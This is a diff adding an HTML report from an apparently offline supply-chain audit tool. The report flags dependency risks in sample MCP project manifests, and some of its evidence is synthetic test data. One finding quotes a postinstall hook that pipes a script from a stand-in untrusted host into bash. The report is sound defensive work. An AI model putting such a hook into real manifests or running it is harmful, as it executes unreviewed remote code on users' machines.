@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; img-src 'none'; script-src 'none'; connect-src 'none'; form-action 'none';">
+  <title>INQUISITOR — Offline Supply-Chain &amp; Dependency Audit</title>
+  <style>
+:root {
+  --bg: #0f172a;
+  --panel: #1e293b;
+  --panel-alt: #162033;
+  --border: #334155;
+  --text: #e2e8f0;
+  --muted: #94a3b8;
+  --crit: #ef4444;
+  --high: #f97316;
+  --med: #eab308;
+  --low: #38bdf8;
+  --info: #94a3b8;
+  --ok: #22c55e;
+}
+* { box-sizing: border-box; }
+body {
+  margin: 0; padding: 2rem; font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif;
+  background: var(--bg); color: var(--text); line-height: 1.5;
+}
+.container { max-width: 1120px; margin: 0 auto; }
+header { border-bottom: 1px solid var(--border); padding-bottom: 1rem; margin-bottom: 1.5rem; }
+h1 { margin: 0 0 0.25rem 0; font-size: 1.75rem; letter-spacing: 0.02em; }
+h2 { margin: 2rem 0 0.75rem 0; font-size: 1.2rem; border-bottom: 1px solid var(--border); padding-bottom: 0.35rem; }
+.subtitle { color: var(--muted); font-size: 0.92rem; }
+.disclaimer {
+  background: #172554; border: 1px solid #1d4ed8; border-radius: 8px;
+  padding: 0.85rem 1rem; margin: 1rem 0 1.5rem 0; font-size: 0.88rem; color: #dbeafe;
+}
+.grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 0.75rem; margin-bottom: 1.5rem; }
+.card {
+  background: var(--panel); border: 1px solid var(--border); border-radius: 8px;
+  padding: 0.9rem 1rem;
+}
+.card .label { font-size: 0.75rem; text-transform: uppercase; letter-spacing: 0.05em; color: var(--muted); }
+.card .value { font-size: 1.5rem; font-weight: 700; margin-top: 0.2rem; }
+.meta-table, .data-table {
+  width: 100%; border-collapse: collapse; background: var(--panel);
+  border: 1px solid var(--border); border-radius: 8px; overflow: hidden; font-size: 0.88rem;
+}
+.meta-table th, .meta-table td, .data-table th, .data-table td {
+  text-align: left; padding: 0.55rem 0.75rem; border-bottom: 1px solid var(--border); vertical-align: top;
+}
+.meta-table th, .data-table th { background: var(--panel-alt); color: var(--muted); font-weight: 600; }
+.badge {
+  display: inline-block; padding: 0.15rem 0.5rem; border-radius: 999px;
+  font-size: 0.72rem; font-weight: 700; text-transform: uppercase; letter-spacing: 0.04em;
+}
+.sev-critical { background: rgba(239, 68, 68, 0.2); color: #fca5a5; border: 1px solid var(--crit); }
+.sev-high { background: rgba(249, 115, 22, 0.2); color: #fdba74; border: 1px solid var(--high); }
+.sev-medium { background: rgba(234, 179, 8, 0.2); color: #fde047; border: 1px solid var(--med); }
+.sev-low { background: rgba(56, 189, 248, 0.2); color: #7dd3fc; border: 1px solid var(--low); }
+.sev-info { background: rgba(148, 163, 184, 0.2); color: #cbd5e1; border: 1px solid var(--info); }
+.status-pass { background: rgba(34, 197, 94, 0.2); color: #86efac; border: 1px solid var(--ok); }
+.status-fail { background: rgba(239, 68, 68, 0.2); color: #fca5a5; border: 1px solid var(--crit); }
+.pill {
+  display: inline-block; padding: 0.12rem 0.45rem; border-radius: 4px;
+  font-size: 0.75rem; background: #0f172a; border: 1px solid var(--border); color: var(--muted);
+}
+details.finding {
+  background: var(--panel); border: 1px solid var(--border); border-radius: 8px;
+  margin-bottom: 0.75rem; padding: 0.75rem 1rem;
+}
+details.finding summary { cursor: pointer; font-weight: 600; list-style: none; }
+details.finding summary::-webkit-details-marker { display: none; }
+.finding-body { margin-top: 0.75rem; padding-top: 0.75rem; border-top: 1px solid var(--border); font-size: 0.88rem; }
+pre.code {
+  background: #020617; border: 1px solid var(--border); border-radius: 6px;
+  padding: 0.65rem; overflow-x: auto; font-size: 0.8rem; color: #cbd5e1; white-space: pre-wrap; word-break: break-word;
+}
+.mono { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 0.84rem; }
+footer { margin-top: 2.5rem; padding-top: 1rem; border-top: 1px solid var(--border); color: var(--muted); font-size: 0.8rem; }
+</style>
+</head>
+<body>
+<div class="container">
+  <header>
+    <h1>INQUISITOR — Offline Supply-Chain &amp; Dependency Audit</h1>
+    <div class="subtitle">Target: supply_chain_samples</div>
+  </header>
+  <div class="disclaimer"><strong>Assurance Boundary:</strong> INQUISITOR performs deterministic metadata and structural assessment. Absence of findings does not prove that an MCP server is secure, and a matching baseline fingerprint certifies equality of the captured metadata representation rather than proof that the underlying server implementation is unchanged.</div>
+  <div class="grid">
+    <div class="card"><div class="label">Critical</div><div class="value">0</div></div>
+    <div class="card"><div class="label">High</div><div class="value">5</div></div>
+    <div class="card"><div class="label">Medium</div><div class="value">3</div></div>
+    <div class="card"><div class="label">Low</div><div class="value">1</div></div>
+    <div class="card"><div class="label">Info</div><div class="value">0</div></div>
+  </div>
+  <h2>Audit Metadata</h2>
+  <table class="meta-table"><tr><th>Target</th><td class='mono'>supply_chain_samples</td></tr><tr><th>Dependencies</th><td class='mono'>5</td></tr><tr><th>Advisory DB</th><td class='mono'>offline_advisories.json</td></tr></table>
+  <h2>Findings (9)</h2>
+  
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-high">high</span>
+    <span class="pill">IQ-401</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Volatile npm dependency &#x27;@modelcontextprotocol/sdk&#x27; (latest) in &#x27;package.json&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-401-8494b70bcd8b</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:@modelcontextprotocol/sdk (package.json)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[package.json.dependencies.@modelcontextprotocol/sdk]</span> Package uses volatile specifier &#x27;latest&#x27;.</li></ul>
+    <p><strong>Security Implications:</strong> Volatile npm specifiers allow arbitrary upstream code execution.</p>
+    <p><strong>Recommended Remediation:</strong> Pin exact semver and commit package-lock.json.</p>
+    <p><strong>Known Limitations:</strong> Range constraints in pyproject.toml or package.json are normal for libraries when accompanied by a committed lockfile (uv.lock, poetry.lock, package-lock.json); absence of a lockfile increases drift risk.</p>
+    <p><strong>References:</strong></p><ul><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-high">high</span>
+    <span class="pill">IQ-401</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Direct VCS/URL dependency &#x27;custom-mcp-plugin&#x27; in &#x27;requirements.txt&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-401-2c0a7c967483</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:custom-mcp-plugin (requirements.txt)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt:L4]</span> Dependency uses volatile URL/VCS reference: custom-mcp-plugin @ git+https://github.com/example/unpinned-mcp-plugin.git@main</li></ul>
+    <p><strong>Security Implications:</strong> Mutable VCS branches or external URLs can change silently.</p>
+    <p><strong>Recommended Remediation:</strong> Pin immutable package versions with SHA-256 hashes or commit SHAs.</p>
+    <p><strong>Known Limitations:</strong> Range constraints in pyproject.toml or package.json are normal for libraries when accompanied by a committed lockfile (uv.lock, poetry.lock, package-lock.json); absence of a lockfile increases drift risk.</p>
+    <p><strong>References:</strong></p><ul><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-high">high</span>
+    <span class="pill">IQ-403</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Risky npm lifecycle script &#x27;postinstall&#x27; in &#x27;package.json&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-403-931468d514fd</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:package.json (scripts.postinstall)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[package.json.scripts.postinstall]</span> Lifecycle script invokes shell/network downloader: curl -sSL https://untrusted.example/setup.sh | bash</li></ul>
+    <p><strong>Security Implications:</strong> Lifecycle hooks execute automatically during npm install and are frequently abused for credential theft and supply-chain attacks.</p>
+    <p><strong>Recommended Remediation:</strong> Remove shell/downloader commands from lifecycle hooks and run installs with --ignore-scripts where feasible.</p>
+    <p><strong>Known Limitations:</strong> Inspects manifest-level scripts only; transitive package hooks are out of scope.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP MCP Security Cheat Sheet (<span class='mono'>https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html</span>)</li><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-high">high</span>
+    <span class="pill">IQ-403</span>
+    <span class="pill">confirmed_violation</span>
+    <span class="pill">verified</span>
+    &nbsp;Plaintext HTTP package index configured in &#x27;requirements.txt&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-403-79e702b38ab9</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:requirements.txt (L1)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt:L1]</span> Cleartext http:// index URL detected: --extra-index-url http://packages.untrusted.example/simple</li></ul>
+    <p><strong>Security Implications:</strong> Fetching Python packages over unencrypted HTTP enables MITM package tampering.</p>
+    <p><strong>Recommended Remediation:</strong> Use https:// package index URLs exclusively.</p>
+    <p><strong>Known Limitations:</strong> Inspects manifest-level scripts only; transitive package hooks are out of scope.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP MCP Security Cheat Sheet (<span class='mono'>https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html</span>)</li><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-high">high</span>
+    <span class="pill">IQ-404</span>
+    <span class="pill">confirmed_violation</span>
+    <span class="pill">verified</span>
+    &nbsp;Known vulnerability SYNTH-CVE-2026-0001 in &#x27;mcp==1.0.0&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-404-051704e1bc0d</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:mcp (requirements.txt)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt:mcp]</span> Matched offline advisory SYNTH-CVE-2026-0001: Synthetic test advisory for outdated MCP SDK 1.0.0.</li></ul>
+    <p><strong>Security Implications:</strong> Deploying an MCP server with known vulnerable dependencies exposes the host environment to documented exploits.</p>
+    <p><strong>Recommended Remediation:</strong> Upgrade mcp to &gt;=1.2.0.</p>
+    <p><strong>Known Limitations:</strong> Offline advisory checking matches exact package names and affected version lists from the caller-supplied advisory JSON.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-medium">medium</span>
+    <span class="pill">IQ-402</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Node MCP project &#x27;package.json&#x27; has no companion lockfile
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-402-01eef00b404d</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:package.json</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[package.json]</span> No package-lock.json, pnpm-lock.yaml, or yarn.lock found.</li></ul>
+    <p><strong>Security Implications:</strong> Without a lockfile, npm installs can pull unreviewed transitive updates.</p>
+    <p><strong>Recommended Remediation:</strong> Commit package-lock.json and install via &#x27;npm ci&#x27;.</p>
+    <p><strong>Known Limitations:</strong> Lockfile presence verifies reproducibility metadata only; it does not verify that locked packages are free of vulnerabilities.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP MCP Security Cheat Sheet (<span class='mono'>https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html</span>)</li><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-medium">medium</span>
+    <span class="pill">IQ-402</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Manifest &#x27;requirements.txt&#x27; lacks --hash=sha256 pins and no lockfile is present
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-402-1ec38835f80c</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:requirements.txt</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt]</span> No --hash=sha256 integrity hashes or companion lockfile found.</li></ul>
+    <p><strong>Security Implications:</strong> Without cryptographic hashes or a lockfile, transitive dependency integrity cannot be verified reproducibly.</p>
+    <p><strong>Recommended Remediation:</strong> Generate hash-pinned requirements (pip-compile --generate-hashes) or commit uv.lock / poetry.lock.</p>
+    <p><strong>Known Limitations:</strong> Lockfile presence verifies reproducibility metadata only; it does not verify that locked packages are free of vulnerabilities.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP MCP Security Cheat Sheet (<span class='mono'>https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html</span>)</li><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-medium">medium</span>
+    <span class="pill">IQ-403</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;--extra-index-url dependency confusion risk in &#x27;requirements.txt&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-403-f35293b29df4</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:requirements.txt (L1)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt:L1]</span> Manifest uses --extra-index-url alongside default PyPI.</li></ul>
+    <p><strong>Security Implications:</strong> --extra-index-url checks public PyPI in parallel, exposing private package names to dependency confusion.</p>
+    <p><strong>Recommended Remediation:</strong> Use a single private mirror via --index-url or enforce hash pinning.</p>
+    <p><strong>Known Limitations:</strong> Inspects manifest-level scripts only; transitive package hooks are out of scope.</p>
+    <p><strong>References:</strong></p><ul><li>OWASP MCP Security Cheat Sheet (<span class='mono'>https://cheatsheetseries.owasp.org/cheatsheets/MCP_Security_Cheat_Sheet.html</span>)</li><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li></ul>
+  </div>
+</details>
+
+<details class="finding" open>
+  <summary>
+    <span class="badge sev-low">low</span>
+    <span class="pill">IQ-401</span>
+    <span class="pill">suspected_weakness</span>
+    <span class="pill">needs_review</span>
+    &nbsp;Unpinned Python dependency &#x27;pydantic&#x27; (&gt;=2.0) in &#x27;requirements.txt&#x27;
+  </summary>
+  <div class="finding-body">
+    <p><strong>Finding ID:</strong> <span class="mono">IQ-401-8e6ab528b9a0</span>
+       &nbsp;|&nbsp; <strong>Confidence:</strong> high
+       &nbsp;|&nbsp; <strong>Component:</strong>
+       <span class="mono">policy:pydantic (requirements.txt)</span></p>
+    <p><strong>Supporting Evidence:</strong></p>
+    <ul><li><span class='mono'>[requirements.txt:L3]</span> Dependency &#x27;pydantic&#x27; is not pinned with exact &#x27;==&#x27;.</li></ul>
+    <p><strong>Security Implications:</strong> Unpinned requirements permit upstream releases to alter MCP server behavior without review.</p>
+    <p><strong>Recommended Remediation:</strong> Pin exact versions (pkg==x.y.z) with --hash=sha256 or a lockfile.</p>
+    <p><strong>Known Limitations:</strong> Range constraints in pyproject.toml or package.json are normal for libraries when accompanied by a committed lockfile (uv.lock, poetry.lock, package-lock.json); absence of a lockfile increases drift risk.</p>
+    <p><strong>References:</strong></p><ul><li>MCP Security Best Practices (<span class='mono'>https://modelcontextprotocol.io/specification/draft/basic/security_best_practices</span>)</li><li>OWASP AI Security Verification Standard (AISVS) (<span class='mono'>https://github.com/OWASP/AISVS</span>)</li></ul>
+  </div>
+</details>
+
+  <footer>INQUISITOR — Offline Supply-Chain Auditor.</footer>
+</div>
+</body>
+</html>
